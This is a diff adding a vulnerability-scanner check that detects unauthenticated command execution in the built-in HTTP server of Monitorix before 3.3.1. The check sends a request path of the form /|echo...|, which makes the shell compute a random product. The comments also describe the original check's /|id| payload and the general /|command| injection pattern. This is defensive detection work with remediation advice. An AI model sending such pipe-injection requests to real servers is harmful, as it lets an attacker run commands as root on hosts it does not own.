@@ -1,0 +1,110 @@
+# Monitorix built-in HTTP server < 3.3.1 — command execution through the request path
+#
+# monitorix-httpd (lib/HTTPServer.pm, handle_request) turns the request path into a file name
+# and reads it with Perl's two-argument open(IN, $target). A path such as /|cmd| survives the
+# "../" and slash clean-up and is opened as a pipe: the shell runs cmd, as the user monitorix
+# runs as (root by default), and its output is written to the connection ahead of the 404 page.
+# Monitorix 3.3.1 sanitizes the input ("Fixed to correctly sanitize the input string in the
+# built-in HTTP server", Changes 3.3.1, 21-Nov-2013).
+#
+# Detection (QoD 97, benign proof): the page must carry the "Server: Monitorix HTTP Server" header
+# (any response of the built-in server does). Then GET /|echo${IFS}NOCTIS$((a*b))| is sent over a raw
+# connection (the request line has to stay verbatim), with a and b random. The request carries only the
+# expression; finding NOCTIS<a*b> in the reply proves that a shell ran it. A server that merely echoes
+# the request path (the 404 page prints it) prints the expression, not the product.
+#
+# Differences from the source check, which sends /|id| and looks for uid=...gid=... after finding
+# "Monitorix" in the headers: the proof is a computed marker (nothing about the host is read), the
+# banner is taken from the response header of an ordinary request, and no directory list is tried,
+# since the built-in server has no CGI directories to search.
+#
+# No CVE is assigned to this flaw (Bugtraq 63913); the feed has no CVSS score of its own.
+#
+# Source: OpenVAS/Greenbone NVT 2013/gb_monitorix_63913.nasl (GPL-2.0-only).
+uid: e5f26e78-2d04-4255-8822-c415c6b331c5
+name: "Monitorix built-in HTTP server < 3.3.1 remote command execution"
+description: |
+  The built-in HTTP server of Monitorix before 3.3.1 reads the file named by the request path with a
+  two-argument Perl open() and does not sanitize pipe characters, so a request for a path such as
+  /|command| runs the command on the monitored host (as root in the default setup), without
+  authentication. Fixed in 3.3.1.
+
+  The test first checks that the server announces itself as "Monitorix HTTP Server" in its Server
+  response header. It then requests a path that makes the shell print a fixed word followed by the
+  product of two random numbers. The request contains only the arithmetic expression, so the
+  finding is reported only when the computed product comes back in the reply, which shows that the
+  expression was executed. Nothing is written to the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.20
+tags: [monitorix, monitoring, perl, rce, command-injection, unauthenticated, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://github.com/mikaku/Monitorix/blob/master/Changes"
+  - "http://www.securityfocus.com/bid/63913"
+  # OpenVAS/Greenbone NASL 2013/gb_monitorix_63913.nasl (GPL-2.0-only)
+
+steps:
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(500, 999);
+      let b = rand_int(500, 999);
+      #{ a: "" + a, b: "" + b, marker: "NOCTIS" + (a * b) }
+
+  - id: init-banner
+    action: set_var
+    var_name: front
+    var_value: {status: 0, headers: {}}
+
+  - id: front-page
+    action: http_request
+    method: GET
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: front
+
+  - id: gate
+    action: script
+    store_as: is_monitorix
+    code: |
+      front.status > 0 && "server" in front.headers
+        && stridx(front.headers["server"], "Monitorix HTTP Server") >= 0
+
+  - id: exec
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /|echo${IFS}NOCTIS$(({{p.a}}*{{p.b}}))| HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: "is_monitorix"
+    store_as: resp
+
+  - id: check
+    action: script
+    condition: "is_monitorix && resp.connected"
+    code: |
+      let b = if type_of(resp.banner) == "string" { resp.banner } else { "" };
+      stridx(b, p.marker) >= 0
+    store_as: ok
+
+  - id: report
+    action: match
+    source: ok
+    pattern: "^true$"
+    condition: "is_monitorix"
+    on_match:
+      finding:
+        title: "Monitorix built-in HTTP server command execution (version < 3.3.1)"
+        description: "A request for /|echo NOCTIS<a*b>| to the Monitorix HTTP server made a shell compute the product of two random numbers and return it, so the server runs commands taken from the request path. Monitorix 3.3.1 sanitizes the path."
+        remediation: "Upgrade Monitorix to 3.3.1 or later, and do not expose the built-in HTTP server to untrusted networks (it runs as root by default); restrict it with hosts_allow or put it behind a reverse proxy that only forwards the graph URLs."
+        confidence_delta: 0.77
+        qod: 97
+        evidence: "GET /|echo${IFS}NOCTIS$(({{p.a}}*{{p.b}}))| returned {{p.marker}}"
+      stop: true
